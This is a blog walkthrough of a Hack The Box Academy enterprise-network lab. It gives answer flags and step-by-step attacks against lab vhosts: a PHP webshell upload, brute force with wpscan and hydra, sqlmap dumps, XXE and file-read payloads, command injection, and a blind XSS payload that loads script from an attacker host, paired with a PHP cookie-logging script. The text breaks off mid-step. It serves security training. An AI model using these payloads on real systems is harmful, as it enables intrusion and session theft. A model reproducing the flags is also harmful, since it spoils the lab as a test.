@@ -1,0 +1,3039 @@
+# HTB Labs: Part 13 - Attacking Enterprise Networks - Full Solutions
+
+source: https://3bdo-fathi.github.io/posts/htb-academy-part-13-attacking-enterprise-networks/
+
+Series navigation (top of a post). Styles live in assets/css/editorial.css 
+
+Welcome to Part 13 of our hands-on walkthrough series covering the Hack The Box (HTB) Academy Certified Penetration Testing Specialist (CPTS) track. This series breaks down offensive tradecraft from initial enumeration to privilege escalation, network pivoting, and Active Directory exploitation, focused on underlying mechanics and practical remediation.
+
+In this installment, we conduct an exhaustive technical deep-dive into Attacking Enterprise Networks (Tier III • Hard • Offensive). We break down the underlying mechanics of multi-tiered enterprise network penetration testing, lateral movement, pivoting across segmented VLANs, defense evasion, and full-scope adversary simulation, dissect hands-on offensive vectors, analyze realistic defensive telemetry, and walk through the lab exercises step-by-step with practical methodology notes.
+
+## Module Specifications & Target Architecture
+
+| Attribute | Specification |
+
+| Module Name | Attacking Enterprise Networks |
+
+| Official HTB Academy Track | https://academy.hackthebox.com/module/164 |
+
+| Curriculum Tier & Difficulty | Tier III • Hard |
+
+| Certification Pathway | HTB Certified Penetration Testing Specialist (CPTS) (Part 13 of 41) |
+
+| Author & Technical Attribution | Abdulrahman M. Fathi (0x3bdo) |
+
+| Content Focus | Hands-on Walkthrough & Remediation |
+
+## Key Technical Takeaways
+
+- Network Segmentation Traversal: Navigates complex internal network boundaries, firewalls, and isolated DMZ subnets using proxy chains and reverse tunnels.
+
+- Lateral Movement Tradecraft: Moves horizontally across Windows and Linux domains using WinRM, WMI, SSH, and Pass-the-Hash protocols.
+
+- Host Enumeration & Situational Awareness: Audits compromised endpoints for sensitive documentation, cached credentials, and network routing tables.
+
+- Adversary Infrastructure Staging: Deploys scalable multi-hop command and control architectures to maintain persistent internal access.
+
+- Engagement Synthesis: Correlates multi-host vulnerabilities into comprehensive attack chains that compromise enterprise business objectives.
+
+## Executive Summary & Assessment Scope
+
+Enterprise penetration testing transcends isolated host exploitation, demanding the ability to navigate segmented networks, bypass defensive controls, and compromise multi-tier Active Directory forests.
+
+In this advanced module, we execute a full-scale simulated enterprise assessment. We breach external perimeters, establish multi-hop pivots across restricted subnets, harvest domain credentials, exploit internal management servers, and compromise high-value enterprise targets, providing rigorous technical breakdowns and flag solutions for every exercise.
+
+## Hands-on Lab Walkthrough & Methodology
+
+### Attacking Enterprise Networks
+
+Attacking Enterprise Networks:
+
+Before we begin: throughout the module we will need to configure our
+pwnbox /etc/hosts File by adding the line:
+[target machine IP] [required vhosts]
+To link the vhost to the target IP address. For example:
+
+It can be done with the command
+
+```
+1
+sudo nano /etc/hosts
+```
+
+then pasting the configuration modification, and save and exit with ctrl+x.
+Throughout the module this process would be called ‘initial configuration’
+
+[img: Figure 1.1 — Lab execution and output verification (Page 1)]
+
+### External Information Gathering
+
+Lab Question (Page 2): Perform a banner grab of the services listening on the target host and find a non-standard service banner . Submit the name as your answer (format: word_word_word)
+
+Flag / Answer: `1337_HTB_DNS`
+
+#### Technical Methodology & Exploit Execution:
+
+First, we will need do initial configuration on vhost
+‘inlanefreight.local’ and the target IP.
+
+Now let’s run nmap to check for any non-standard services, we will use the
+command:
+
+```
+1
+sudo nmap --open inlanefreight.local -p 1-10000
+```
+
+where our target of course is ‘inlanefreight.local’ (which we linked to the target
+machine IP), scanning for the first 1000 ports, displaying what of them are
+open:
+
+Let’s inspect it further with the command:
+
+```
+1
+sudo nmap inlanefreight.local --open -p 1-10000 -A -oA
+```
+
+inlanefreight_ept_tcp_all_svc
+saving the output in an output file called ‘inlanefreight_ept_tcp_all_svc’, as the
+output result is way way too much long and noicy, here is a small sample of it:
+
+[img: Figure 2.1 — Lab execution and output verification (Page 2)]
+Figure 2.1 — Lab execution and output verification (Page 2)
+
+#### Technical Methodology & Exploit Execution:
+
+egrep -v “^#|Status: Up” inlanefreight_ept_tcp_all_svc.gnmap
+| cut -d ‘ ‘ -f4- | tr ‘,’ ‘\n’ | sed -e ‘s/^[ \t]*//’ | awk
+-F ‘/’ ‘{print $7}’ | grep -v “^$” | sort | uniq -c | sort -
+k 1 -nr
+
+And we have the answer here as ‘unknown banner’.
+
+[img: Figure 3.1 — Lab execution and output verification (Page 3)]
+Figure 3.1 — Lab execution and output verification (Page 3)
+
+[img: Figure 3.2 — Lab execution and output verification (Page 3)]
+Figure 3.2 — Lab execution and output verification (Page 3)
+
+[img: Figure 3.3 — Lab execution and output verification (Page 3)]
+Figure 3.3 — Lab execution and output verification (Page 3)
+
+[img: Figure 3.4 — Lab execution and output verification (Page 3)]
+Figure 3.4 — Lab execution and output verification (Page 3)
+
+Lab Question (Page 4): Perform a DNS Zone Transfer against the target and find a flag. Submit the flag value as your answer (flag format: HTB{ }).
+
+Flag / Answer: `HTB{DNs_ZOn3_Tr@nsf3r}`
+
+#### Technical Methodology & Exploit Execution:
+
+we will run zone transfer on the domain using the command:
+
+```
+1
+dig axfr inlanefreight.local @inlanefreight.local
+```
+
+We can see the flag under the subdomain ‘flag.inlanefreight.local’
+
+Lab Question: What is the FQDN of the associated subdomain?
+
+Flag / Answer: `flag.inlanefreight.local`
+
+#### Technical Methodology & Exploit Execution:
+
+See above.
+
+Lab Question: Perform vhost discovery. What additional vhost exists? (one word)
+
+Flag / Answer: `monitoring`
+
+#### Technical Methodology & Exploit Execution:
+
+We will run the command
+
+```
+1
+2
+3
+ffuf -w /usr/share/seclists/Discovery/DNS/namelist.txt:FUZZ
+-u http://inlanefreight.local/ -H
+'Host:FUZZ.inlanefreight.local' -fs 15157
+```
+
+to use ‘ffuf’ tool to brute force subdomains, using the wordlist namelist.txt
+which is built in, in the box in the path
+‘/usr/share/seclists/Discovery/DNS/namelist.txt’:
+
+[img: Figure 4.1 — Lab execution and output verification (Page 4)]
+Figure 4.1 — Lab execution and output verification (Page 4)
+
+### Service Enumeration & Exploitation
+
+Lab Question (Page 5): Enumerate the accessible services and find a flag. Submit the flag value as your answer (flag format: HTB{ }).
+
+Flag / Answer: `HTB{0eb0ab788df18c3115ac43b1c06ae6c4}`
+
+#### Technical Methodology & Exploit Execution:
+
+we will check the ftp service, we will run the command:
+`ftp <target-IP>`
+and on the credentials we will enter ‘anonymous’ for username and blank
+password:
+
+[img: Figure 5.1 — Lab execution and output verification (Page 5)]
+Figure 5.1 — Lab execution and output verification (Page 5)
+
+[img: Figure 5.2 — Lab execution and output verification (Page 5)]
+Figure 5.2 — Lab execution and output verification (Page 5)
+
+#### Technical Methodology & Exploit Execution:
+
+get flag.txt
+
+Let’s exit the ftp server, and cat the flag we had just downloaded:
+
+[img: Figure 6.1 — Lab execution and output verification (Page 6)]
+Figure 6.1 — Lab execution and output verification (Page 6)
+
+[img: Figure 6.2 — Lab execution and output verification (Page 6)]
+Figure 6.2 — Lab execution and output verification (Page 6)
+
+### Web Enumeration & Exploitation
+
+Lab Question (Page 7): Use the IDOR vulnerability to find a flag. Submit the flag value as your answer (flag format: HTB{}).
+
+Flag / Answer: `HTB{8f40ecf17f681612246fa5728c159e46}`
+
+#### Technical Methodology & Exploit Execution:
+
+First, we will need do initial configuration on vhost
+‘careers.inlanefreight.local’ and the target IP .
+When its done, let’s enter in the pwnbox browser the URL:
+‘http://careers.inlanefreight.local’
+
+let’s create an account:
+
+Then let’s login to it
+
+[img: Figure 7.1 — Lab execution and output verification (Page 7)]
+Figure 7.1 — Lab execution and output verification (Page 7)
+
+[img: Figure 7.2 — Lab execution and output verification (Page 7)]
+Figure 7.2 — Lab execution and output verification (Page 7)
+
+[img: Figure 7.3 — Lab execution and output verification (Page 7)]
+Figure 7.3 — Lab execution and output verification (Page 7)
+
+And now when are logged in:
+
+Here are the main dashboard of our user, pay attention that our user was
+assigned the ‘id’ parameter of ‘9’ .
+Now – IDOR attack means ‘Insecure Direct Object Reference’, so let’s try to
+change the ID value to something else.. let’s say 1:
+
+We got the job list of another user! (note, it will not work without registering
+first to our own user).
+After some trial and error, let’s try id=4:
+
+[img: Figure 8.1 — Lab execution and output verification (Page 8)]
+Figure 8.1 — Lab execution and output verification (Page 8)
+
+[img: Figure 8.2 — Lab execution and output verification (Page 8)]
+Figure 8.2 — Lab execution and output verification (Page 8)
+
+[img: Figure 8.3 — Lab execution and output verification (Page 8)]
+Figure 8.3 — Lab execution and output verification (Page 8)
+
+Lab Question (Page 9): Exploit the HTTP verb tampering vulnerability to find a flag. Submit the flag value as your answer (flag format: HTB{}).
+
+Flag / Answer: `HTB{57c7f6d939eeda90aa1488b15617b9fa}`
+
+#### Technical Methodology & Exploit Execution:
+
+First, we will need do initial configuration on vhost
+‘dev.inlanefreight.local’ and the target IP .
+
+Now, let’s use ‘gobuster’ to enumerate the domain for pages, we will use the
+wordlist ‘common.txt’ in ‘/usr/share/seclists/Discovery/Web-
+Content/common.txt’ built in in the pwnbox.
+We will use the command:
+
+```
+1
+2
+gobuster dir -u http://dev.inlanefreight.local -w /usr/share/seclists/Discovery/Web-Content/common.txt -x .php
+-t 300
+```
+
+where dev.inlanefreight.local is our vhost of course:
+
+*
+*
+
+[img: Figure 9.1 — Lab execution and output verification (Page 9)]
+Figure 9.1 — Lab execution and output verification (Page 9)
+
+[img: Figure 9.2 — Lab execution and output verification (Page 9)]
+Figure 9.2 — Lab execution and output verification (Page 9)
+
+Let’s attempt to enter the ‘upload.php’ page, the status code is 200 so we
+should succeed:
+
+We got ‘403 forbidden’ response, which contradict the gobuster ‘upload.php’
+status code ‘200’ response.
+We need to examine the page further.
+Let’s use the web investigation and analysis tool ‘burpsuite’:
+burpsuite
+when entering, a burpsuite window will open, select ‘next’ and ‘start’ until we
+see the burpsuite main dashboard:
+
+Let’s go to ‘proxy’  →  ‘open browser:
+
+[img: Figure 10.1 — Lab execution and output verification (Page 10)]
+Figure 10.1 — Lab execution and output verification (Page 10)
+
+[img: Figure 10.2 — Lab execution and output verification (Page 10)]
+Figure 10.2 — Lab execution and output verification (Page 10)
+
+[img: Figure 10.3 — Lab execution and output verification (Page 10)]
+Figure 10.3 — Lab execution and output verification (Page 10)
+
+A specialized burpsuite browser will be opened:
+
+Let’s enter it the URL ‘http://dev.inlanefreight.local/upload.php’:
+The proxy window got the http request to that URL:
+
+Let’s right click on the request, and send it to a repeater:
+
+[img: Figure 11.1 — Lab execution and output verification (Page 11)]
+Figure 11.1 — Lab execution and output verification (Page 11)
+
+[img: Figure 11.2 — Lab execution and output verification (Page 11)]
+Figure 11.2 — Lab execution and output verification (Page 11)
+
+[img: Figure 11.3 — Lab execution and output verification (Page 11)]
+Figure 11.3 — Lab execution and output verification (Page 11)
+
+[img: Figure 11.4 — Lab execution and output verification (Page 11)]
+Figure 11.4 — Lab execution and output verification (Page 11)
+
+Then we open the request in the repeater:
+
+Now the request in the repeater, let’s hit send:
+
+Here is the response, and the ‘403 Forbidden’
+Let’s change the ‘GET’ status code in the request to ‘OPTIONS’:
+
+The ‘OPTIONS’ status code tells us, among others, what kind of status codes
+the server accepts,
+In this case its: ‘GET’ , ‘POST’ , ‘PUT’ , ‘TRACK’ , ‘OPTIONS’.
+The relevant status for our case is ‘TRACK’. Let’s try it:
+
+[img: Figure 12.1 — Lab execution and output verification (Page 12)]
+Figure 12.1 — Lab execution and output verification (Page 12)
+
+[img: Figure 12.2 — Lab execution and output verification (Page 12)]
+Figure 12.2 — Lab execution and output verification (Page 12)
+
+[img: Figure 12.3 — Lab execution and output verification (Page 12)]
+Figure 12.3 — Lab execution and output verification (Page 12)
+
+We can see in the response the property: ‘X-Custom-IP-Autorization’ , which
+value is ‘172.18.0.1’ – not our IP .
+
+Let’s in the request, set the property to ‘127.0.0.1’ (localhost):
+
+- *
+
+It seems we got a proper successful response.
+Let’s right click on the response window, and select ‘Show response in browser’:
+
+[img: Figure 13.1 — Lab execution and output verification (Page 13)]
+Figure 13.1 — Lab execution and output verification (Page 13)
+
+[img: Figure 13.2 — Lab execution and output verification (Page 13)]
+Figure 13.2 — Lab execution and output verification (Page 13)
+
+[img: Figure 13.3 — Lab execution and output verification (Page 13)]
+Figure 13.3 — Lab execution and output verification (Page 13)
+
+We will get a window providing us a URL to paste in the burpsuite specialized
+browser:
+
+It seems a file upload page.
+Before we select ‘Browse’ to upload file selection, let’s run the commands:
+
+```
+1
+touch webshell.php
+```
+
+```
+1
+echo '<?php system($_GET['cmd']); ?>' > webshell.php
+```
+
+[img: Figure 14.1 — Lab execution and output verification (Page 14)]
+Figure 14.1 — Lab execution and output verification (Page 14)
+
+[img: Figure 14.2 — Lab execution and output verification (Page 14)]
+Figure 14.2 — Lab execution and output verification (Page 14)
+
+[img: Figure 14.3 — Lab execution and output verification (Page 14)]
+Figure 14.3 — Lab execution and output verification (Page 14)
+
+to create php reverse webshell file called ‘webshell.php’:
+
+Next, select ‘Browse’ on the page top right corner, file selection window from
+the device will be opened:
+*note – turn burpsuite Interceptor off at this point, if you are using the
+burpsuite specialized browser from the earlier stages. *
+
+The default option is ‘Custom Files’ . Select ‘All Files’, and then select
+‘webshell.php’ – our created webshell file. Then – select ‘Submit’:
+
+It seems the webserver doesn’t accepts ‘.php’ files.
+Let’s try again, this time – with burpsuite interceptor ON.
+Here is the upload request:
+
+[img: Figure 15.1 — Lab execution and output verification (Page 15)]
+Figure 15.1 — Lab execution and output verification (Page 15)
+
+[img: Figure 15.2 — Lab execution and output verification (Page 15)]
+Figure 15.2 — Lab execution and output verification (Page 15)
+
+[img: Figure 15.3 — Lab execution and output verification (Page 15)]
+Figure 15.3 — Lab execution and output verification (Page 15)
+
+#### Technical Methodology & Exploit Execution:
+
+```
+1
+curl
+```
+
+`http://dev.inlanefreight.local/uploads/webshell.php?cmd=id`
+
+[img: Figure 16.1 — Lab execution and output verification (Page 16)]
+Figure 16.1 — Lab execution and output verification (Page 16)
+
+[img: Figure 16.2 — Lab execution and output verification (Page 16)]
+Figure 16.2 — Lab execution and output verification (Page 16)
+
+[img: Figure 16.3 — Lab execution and output verification (Page 16)]
+Figure 16.3 — Lab execution and output verification (Page 16)
+
+[img: Figure 16.4 — Lab execution and output verification (Page 16)]
+Figure 16.4 — Lab execution and output verification (Page 16)
+
+Ok, the flag will be in ‘../flag.txt’, let’s confirm:
+
+```
+1
+curl http://dev.inlanefreight.local/uploads/webshell.php?cmd=ls%20..
+```
+
+the ‘%20’  is the URL encoding for space, so we effectively run the command ‘ls
+..’ – check the content of the parent directory.
+
+Here is the flag, let’s get it:
+
+```
+1
+curl http://dev.inlanefreight.local/uploads/webshell.php?cmd=cat%20../flag.txt
+```
+
+[img: Figure 17.1 — Lab execution and output verification (Page 17)]
+Figure 17.1 — Lab execution and output verification (Page 17)
+
+[img: Figure 17.2 — Lab execution and output verification (Page 17)]
+Figure 17.2 — Lab execution and output verification (Page 17)
+
+[img: Figure 17.3 — Lab execution and output verification (Page 17)]
+Figure 17.3 — Lab execution and output verification (Page 17)
+
+Lab Question (Page 18): Exploit the WordPress instance and find a flag in the web root. Submit the flag value as your answer (flag format: HTB{}).
+
+Flag / Answer: `HTB{e7134abea7438e937b87608eab0d979c}`
+
+#### Technical Methodology & Exploit Execution:
+
+First, we will need do initial configuration on vhost
+‘ir.inlanefreight.local’ and the target IP .
+
+** Now, before we proceed in the solution – the solution is based on the
+same’s WordPress challenge method in Attacking Common Applications –
+‘Attacking WordPress’ section (pages 9 to 13)
+FULL SOLUTIONS DETAILS ARE THERE, here I will be briefer. **
+
+First, we run:
+
+```
+1
+2
+sudo wpscan -e u -t 500 --url http://ir.inlanefreight.local
+wpscan to enumarate the wordpress based website:
+```
+
+*
+*
+
+We found the username ‘ilfreightwp’.
+Next – let’s download this password list for brute force (we call it
+passwords.txt), and we run the command:
+
+```
+1
+2
+sudo wpscan --url http://ir.inlanefreight.local -P
+passwords.txt -U ilfreightwp
+```
+
+[img: Figure 18.1 — Lab execution and output verification (Page 18)]
+Figure 18.1 — Lab execution and output verification (Page 18)
+
+[img: Figure 18.2 — Lab execution and output verification (Page 18)]
+Figure 18.2 — Lab execution and output verification (Page 18)
+
+#### Technical Methodology & Exploit Execution:
+
+system($_GET[0]);
+in it
+
+When done we can run webshell and use it to get the flag.
+They said the flag is at ‘web root’ , which means ‘/var/www/html’:
+So let’s enter in the browser:
+
+[img: Figure 19.1 — Lab execution and output verification (Page 19)]
+Figure 19.1 — Lab execution and output verification (Page 19)
+
+[img: Figure 19.2 — Lab execution and output verification (Page 19)]
+Figure 19.2 — Lab execution and output verification (Page 19)
+
+Lab Question (Page 20): Enumerate the “status” database and retrieve the password for the “Flag” user. Submit the value as your answer.
+
+Flag / Answer: `1fbea4df249ac4f4881a5da387eb297cf`
+
+#### Technical Methodology & Exploit Execution:
+
+First, we will need do initial configuration on vhost
+‘status.inlanefreight.local’ and the target IP .
+
+Now, let’s open burpsuite:
+burpsuite
+go to ‘proxy’ , open burpsuite browser (interceptor off), go in it to
+‘http://status.inlanefreight.local/’.
+then – we set the interceptor on, and enter some input in the input box (let’s
+say ‘’’:
+
+[img: Figure 20.1 — Lab execution and output verification (Page 20)]
+Figure 20.1 — Lab execution and output verification (Page 20)
+
+[img: Figure 20.2 — Lab execution and output verification (Page 20)]
+Figure 20.2 — Lab execution and output verification (Page 20)
+
+#### Technical Methodology & Exploit Execution:
+
+```
+1
+sqlmap -r sqli.txt --dbms=mysql
+```
+
+select ‘Y’ whenever a selection request appears, for this command and all
+following commands.
+
+The output confirms the target machine indeed uses ‘MySQL’.
+Good, let’s continue with databased enumeration within the MySQL:
+
+```
+1
+sqlmap -r sqli.txt --dbms=mysql --dbs
+```
+
+[img: Figure 21.1 — Lab execution and output verification (Page 21)]
+Figure 21.1 — Lab execution and output verification (Page 21)
+
+[img: Figure 21.2 — Lab execution and output verification (Page 21)]
+Figure 21.2 — Lab execution and output verification (Page 21)
+
+[img: Figure 21.3 — Lab execution and output verification (Page 21)]
+Figure 21.3 — Lab execution and output verification (Page 21)
+
+Output shows that there is a database named ‘status’ , let’s check it:
+
+```
+1
+sqlmap -r sqli.txt --dbms=mysql -D status --tables
+```
+
+There are 2 tables in ‘status’ database, let’s check the ‘users’ table:
+
+```
+1
+sqlmap -r sqli.txt --dbms=mysql -D status -T users --dump
+```
+
+[img: Figure 22.1 — Lab execution and output verification (Page 22)]
+Figure 22.1 — Lab execution and output verification (Page 22)
+
+[img: Figure 22.2 — Lab execution and output verification (Page 22)]
+Figure 22.2 — Lab execution and output verification (Page 22)
+
+[img: Figure 22.3 — Lab execution and output verification (Page 22)]
+Figure 22.3 — Lab execution and output verification (Page 22)
+
+Lab Question (Page 23): Steal an admin’s session cookie and gain access to the support ticketing queue. Submit the flag value for the “John” user as your answer .
+
+Flag / Answer: `HTB{1nS3cuR3_c00k135}`
+
+#### Technical Methodology & Exploit Execution:
+
+First, we will need do initial configuration on vhost
+‘support.inlanefreight.local’ and the target IP .
+Let’s enter the website:
+`http://support.inlanefreight.local/`
+
+And we select ‘Raise Ticket’:
+It gets us to
+`http://support.inlanefreight.local/ticket.php`
+
+[img: Figure 23.1 — Lab execution and output verification (Page 23)]
+Figure 23.1 — Lab execution and output verification (Page 23)
+
+[img: Figure 23.2 — Lab execution and output verification (Page 23)]
+Figure 23.2 — Lab execution and output verification (Page 23)
+
+The first 4 fields values are irrelevant, but on the Message field we put:
+
+```
+1
+'"><script src="http://<attacker-IP>:4444/TESTING_THIS"></script>Message
+```
+
+It will launch an attack called ‘blind cross scripting’ and deliver to a listener the
+value ‘TESTING_THIS’.
+Before we hit ‘send’, first let’s initiate netcat listener:
+
+```
+1
+nc -lnvp 4444
+```
+
+now we press ‘SEND’:
+
+[img: Figure 24.1 — Lab execution and output verification (Page 24)]
+Figure 24.1 — Lab execution and output verification (Page 24)
+
+[img: Figure 24.2 — Lab execution and output verification (Page 24)]
+Figure 24.2 — Lab execution and output verification (Page 24)
+
+[img: Figure 24.3 — Lab execution and output verification (Page 24)]
+Figure 24.3 — Lab execution and output verification (Page 24)
+
+Here it is, the testing works.
+Now we can use it to transfer more sensitive data.
+For that we will create 2 files in the attacking pwnbox:
+The first – index.php, in it we put the content:
+<?php
+if (isset($_GET[‘c’])) {
+$list = explode(“;”, $_GET[‘c’]);
+foreach ($list as $key => $value) {
+$cookie = urldecode($value);
+$file = fopen(“cookies.txt”, “a+”);
+fputs($file, “Victim IP: {$_SERVER[‘REMOTE_ADDR’]} |
+Cookie: {$cookie}\n”);
+fclose($file);
+}
+}
+?>
+
+[img: Figure 25.1 — Lab execution and output verification (Page 25)]
+Figure 25.1 — Lab execution and output verification (Page 25)
+
+[img: Figure 25.2 — Lab execution and output verification (Page 25)]
+Figure 25.2 — Lab execution and output verification (Page 25)
+
+#### Technical Methodology & Exploit Execution:
+
+```
+1
+sudo php -S 0.0.0.0:4444
+```
+
+listener is running..
+
+And we submit another ticket, where in the ‘Message’ field the content is:
+
+```
+1
+'"><script src="http://<attacker-IP>:4444/script.js"></script>'
+```
+
+And SEND..
+
+[img: Figure 26.1 — Lab execution and output verification (Page 26)]
+Figure 26.1 — Lab execution and output verification (Page 26)
+
+[img: Figure 26.2 — Lab execution and output verification (Page 26)]
+Figure 26.2 — Lab execution and output verification (Page 26)
+
+[img: Figure 26.3 — Lab execution and output verification (Page 26)]
+Figure 26.3 — Lab execution and output verification (Page 26)
+
+Here is the session cookie. Let’s insert it to the website cookies editor:
+** note – when I tried it at first, I had an issue with ‘first party isolation’.
+Follow those steps to disable it:
+
+And make sure this is set to false:
+
+And restart the browser. **
+
+[img: Figure 27.1 — Lab execution and output verification (Page 27)]
+Figure 27.1 — Lab execution and output verification (Page 27)
+
+[img: Figure 27.2 — Lab execution and output verification (Page 27)]
+Figure 27.2 — Lab execution and output verification (Page 27)
+
+[img: Figure 27.3 — Lab execution and output verification (Page 27)]
+Figure 27.3 — Lab execution and output verification (Page 27)
+
+Let’s open again the browser on the vhost website:
+
+And we insert the found admin’s session cookie.
+Then – enter login:
+
+We will get to the admin’s dashboard, with all the user’s data:
+
+[img: Figure 28.1 — Lab execution and output verification (Page 28)]
+Figure 28.1 — Lab execution and output verification (Page 28)
+
+[img: Figure 28.2 — Lab execution and output verification (Page 28)]
+Figure 28.2 — Lab execution and output verification (Page 28)
+
+[img: Figure 28.3 — Lab execution and output verification (Page 28)]
+Figure 28.3 — Lab execution and output verification (Page 28)
+
+Lab Question (Page 29): Use the SSRF to Local File Read vulnerability to find a flag. Submit the flag value as your answer (flag format: HTB{}).
+
+Flag / Answer: `HTB{49f0bad299687c62334182178bfd75d8}`
+
+#### Technical Methodology & Exploit Execution:
+
+First, we will need do initial configuration on vhost
+‘tracking.inlanefreight.local’ and the target IP .
+
+Now let’s go to the website:
+
+It looks that we can enter a tracking number, for example entering ‘5’:
+
+Ok.. let’s try entering non-number value:
+
+[img: Figure 29.1 — Lab execution and output verification (Page 29)]
+Figure 29.1 — Lab execution and output verification (Page 29)
+
+[img: Figure 29.2 — Lab execution and output verification (Page 29)]
+Figure 29.2 — Lab execution and output verification (Page 29)
+
+[img: Figure 29.3 — Lab execution and output verification (Page 29)]
+Figure 29.3 — Lab execution and output verification (Page 29)
+
+It takes a word value as well. Now let’s test it further with html injection, let’s
+enter the mark-up
+
+# test
+
+It works, now it is displayed as title.
+
+Let’s try to perform SSRF – Server Side Request Forgery attack, based on this
+guide – we will get the flag by entering this script:
+
+```
+1
+2
+3
+4
+5
+6
+7
+<script>
+x=new XMLHttpRequest;
+x.onload=function(){
+document.write(this.responseText)};
+x.open("GET","file:///flag.txt");
+x.send();
+</script>
+```
+
+[img: Figure 30.1 — Lab execution and output verification (Page 30)]
+Figure 30.1 — Lab execution and output verification (Page 30)
+
+[img: Figure 30.2 — Lab execution and output verification (Page 30)]
+Figure 30.2 — Lab execution and output verification (Page 30)
+
+[img: Figure 30.3 — Lab execution and output verification (Page 30)]
+Figure 30.3 — Lab execution and output verification (Page 30)
+
+Lab Question (Page 31): Register an account and log in to the Gitlab instance. Submit the flag value (flag format : HTB{}).
+
+Flag / Answer: `HTB{32596e8376077c3ef8d5cf52f15279ba}`
+
+#### Technical Methodology & Exploit Execution:
+
+First, we will need do initial configuration on vhost
+‘gitlab.inlanefreight.local’ and the target IP .
+
+Let’s to to the website, and enter ‘register now’:
+
+And create a user.
+When created, we will be in the user’s dashboard, we go to ‘Explore public
+projects:
+
+Then we go to ‘All’ and immediately spot the flag:
+
+[img: Figure 31.1 — Lab execution and output verification (Page 31)]
+Figure 31.1 — Lab execution and output verification (Page 31)
+
+[img: Figure 31.2 — Lab execution and output verification (Page 31)]
+Figure 31.2 — Lab execution and output verification (Page 31)
+
+[img: Figure 31.3 — Lab execution and output verification (Page 31)]
+Figure 31.3 — Lab execution and output verification (Page 31)
+
+Lab Question (Page 32): Use the XXE vulnerability to find a flag. Submit the flag value as your answer (flag format: HTB{}).
+
+Flag / Answer: `HTB{dbca4dc5d99cdb3311404ea74921553c}`
+
+#### Technical Methodology & Exploit Execution:
+
+First, we will need do initial configuration on vhost
+‘shopdev2.inlanefreight.local’ and the target IP .
+Let’s start burpsuite, and open its specialized browser.
+burpsuite
+
+```
+1
+set the interceptor off.
+```
+
+Then let’s enter in the browser to
+`http://shopdev2.inlanefreight.local`
+
+And we are at the login page. Trying the default credentials ‘admin:admin’
+works.
+
+[img: Figure 32.1 — Lab execution and output verification (Page 32)]
+Figure 32.1 — Lab execution and output verification (Page 32)
+
+[img: Figure 32.2 — Lab execution and output verification (Page 32)]
+Figure 32.2 — Lab execution and output verification (Page 32)
+
+And we are in. let’s add some item and go to My Cart:
+
+Set the interceptor on, and select ‘I AGREE’ →  ‘COMPLETE PURCHASE’:
+
+→
+
+[img: Figure 33.1 — Lab execution and output verification (Page 33)]
+Figure 33.1 — Lab execution and output verification (Page 33)
+
+[img: Figure 33.2 — Lab execution and output verification (Page 33)]
+Figure 33.2 — Lab execution and output verification (Page 33)
+
+[img: Figure 33.3 — Lab execution and output verification (Page 33)]
+Figure 33.3 — Lab execution and output verification (Page 33)
+
+[img: Figure 33.4 — Lab execution and output verification (Page 33)]
+Figure 33.4 — Lab execution and output verification (Page 33)
+
+And here is the intercepted burpsuite request:
+
+Let’s send it to a repeater (right click on the request  →  Send to Repeater):
+
+And open the request on the repeater:
+
+[img: Figure 34.1 — Lab execution and output verification (Page 34)]
+Figure 34.1 — Lab execution and output verification (Page 34)
+
+[img: Figure 34.2 — Lab execution and output verification (Page 34)]
+Figure 34.2 — Lab execution and output verification (Page 34)
+
+We will replace the existing xml in the request with this xml script:
+
+```
+1
+2
+3
+4
+5
+6
+7
+8
+9
+10
+11
+12
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE userid [
+<!ENTITY xxetest SYSTEM "file:///flag.txt">
+]>
+<root>
+<subtotal>
+undefined
+</subtotal>
+<userid>
+&xxetest;
+</userid>
+</root>
+```
+
+[img: Figure 35.1 — Lab execution and output verification (Page 35)]
+Figure 35.1 — Lab execution and output verification (Page 35)
+
+[img: Figure 35.2 — Lab execution and output verification (Page 35)]
+Figure 35.2 — Lab execution and output verification (Page 35)
+
+Lab Question (Page 36): Use the command injection vulnerability to find a flag in the web root. Submit the flag value as your answer (flag format: HTB{}).
+
+Flag / Answer: `HTB{bdd8a93aff53fd63a0a14de4eba4cbc1}`
+
+#### Technical Methodology & Exploit Execution:
+
+First, we will need do initial configuration on vhost
+‘monitoring.inlanefreight.local’ and the target IP .
+Opening the website in the browser will get us to a login page:
+
+(and this time the ‘admin:admin’ trick wont work)
+Using the same password.txt list from the wordpress section we will attempt
+bruteforcing the login, we will use hydra tool with the command:
+
+```
+1
+hydra -l admin -P ./passwords.txt
+```
+
+monitoring.inlanefreight.local http-post-form
+“/login.php:username=admin&password=^PASS^:Invalid
+Credentials!”
+to bruteforce the admin user:
+
+The credentials are ‘admin:12qwaszx’, let’s open the website in burpsuite
+browser (interceptor off), and let’s login!
+
+We got to some terminal page.
+Entering:
+help
+
+[img: Figure 36.1 — Lab execution and output verification (Page 36)]
+Figure 36.1 — Lab execution and output verification (Page 36)
+
+[img: Figure 36.2 — Lab execution and output verification (Page 36)]
+Figure 36.2 — Lab execution and output verification (Page 36)
+
+[img: Figure 36.3 — Lab execution and output verification (Page 36)]
+Figure 36.3 — Lab execution and output verification (Page 36)
+
+Gives us the commands we can use, and confirms that terminal holds a
+restricted shell.
+The connection_test looks interesting, for example if we try ‘connection_test
+127.0.0.1’:
+
+There is a connection. Let’s try it again, but this time with burpsuite interceptor
+on:
+
+The intercepted request indicates a request is being sent to ‘ping.php’ page
+Now, when attempting to enter a different IP , let’s say ‘8.8.8.8’:
+
+Will also reveal:
+
+[img: Figure 37.1 — Lab execution and output verification (Page 37)]
+Figure 37.1 — Lab execution and output verification (Page 37)
+
+[img: Figure 37.2 — Lab execution and output verification (Page 37)]
+Figure 37.2 — Lab execution and output verification (Page 37)
+
+[img: Figure 37.3 — Lab execution and output verification (Page 37)]
+Figure 37.3 — Lab execution and output verification (Page 37)
+
+[img: Figure 37.4 — Lab execution and output verification (Page 37)]
+Figure 37.4 — Lab execution and output verification (Page 37)
+
+The the parameter IP in the request is ‘127.0.0.1’ .
+It means that no matter what input we put in the terminal – the IP ‘127.0.0.1’
+(localhost) will be tested, therefore we always get ‘Sucsess’(which the printing
+of which can be client side response and even comes from the server as it
+appears even when the interceptor is on). Anyway let’s get the request to a
+repeater for some trial and error:
+
+For example when I changed in the request itself (and not the terminal) the IP
+to ‘8.8.8.8’ – we got the actual response – no connection.
+We also got the genuine command response.
+From here to command injection the path is short: let’s try enter the next
+parameter: ‘127.0.0.1%0als’
+Where ‘%0a’ is the ascii for new space – a method to bypass restrictions put in
+place:
+
+Here is the flag, the obvious thing to try is to obtain it with
+‘127.0.0.1%0acat%2000112233_flag.txt’, it wont work, as there are protections
